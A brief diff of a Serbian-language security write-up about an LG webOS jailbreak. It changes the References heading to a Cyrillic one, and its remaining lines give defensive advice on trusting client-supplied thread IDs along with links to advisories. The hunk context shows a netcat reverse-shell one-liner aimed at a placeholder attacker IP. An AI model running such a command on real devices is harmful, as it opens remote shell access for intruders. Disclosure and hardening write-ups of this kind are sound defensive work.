@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Ova klasa grešaka nastaje usled verovanja vrednostima izvedenim iz stanja neprivilegovanog klijenta (TID-ovi) i njihovog povezivanja sa privilegovanim signal handlers ili logikom.<sup>[[1]](#references)</sup>
 - Ojačajte zaštitu nametanjem credentials na socket-u, validacijom formata poruka i odvajanjem privilegovanih operacija od eksterno prosleđenih identifikatora niti.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Литература
 
 - [1] [Jailbreak webOS-a iz zabave (samo iz zabave)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS Path Traversal, zaobilaženje autentikacije i potpuno preuzimanje uređaja (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
